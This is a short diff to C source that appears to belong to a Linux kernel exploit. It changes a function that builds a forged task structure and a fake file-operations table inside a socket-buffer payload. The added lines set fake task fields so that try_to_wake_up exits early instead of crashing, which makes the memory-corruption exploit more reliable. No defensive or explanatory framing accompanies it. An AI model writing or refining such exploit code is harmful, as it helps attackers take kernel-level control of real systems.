@@ -947,6 +947,13 @@ int prepare_skb_payload(uintptr_t base, int payload_mode) {
       put64(p, FAKE_TASK_OFF + FAKE_TASK_PI_TOP_TASK_OFF,
             text_addr(INIT_TASK));
       put64(p, FAKE_TASK_OFF + FAKE_TASK_PI_BLOCKED_ON_OFF, 0);
+      /* try_to_wake_up hardening: state=0 makes it bail at the +0x18 gate;
+       * on_rq=0 selects the cpus_ptr path; a real cpumask prevents the
+       * NULL cpus_ptr deref at try_to_wake_up+0x740 (stamp panic). */
+      put64(p, FAKE_TASK_OFF + FAKE_TASK_STATE_OFF, 0);
+      put32(p, FAKE_TASK_OFF + FAKE_TASK_ON_RQ_OFF, 0);
+      put64(p, FAKE_TASK_OFF + FAKE_TASK_CPUS_PTR_OFF,
+            text_addr(CPU_POSSIBLE_MASK));
 
       /* fops table; .llseek MUST be 0 (sacrificed by the rb write). */
       put_fake_fops_table(p, FOPS_TABLE_OFF);
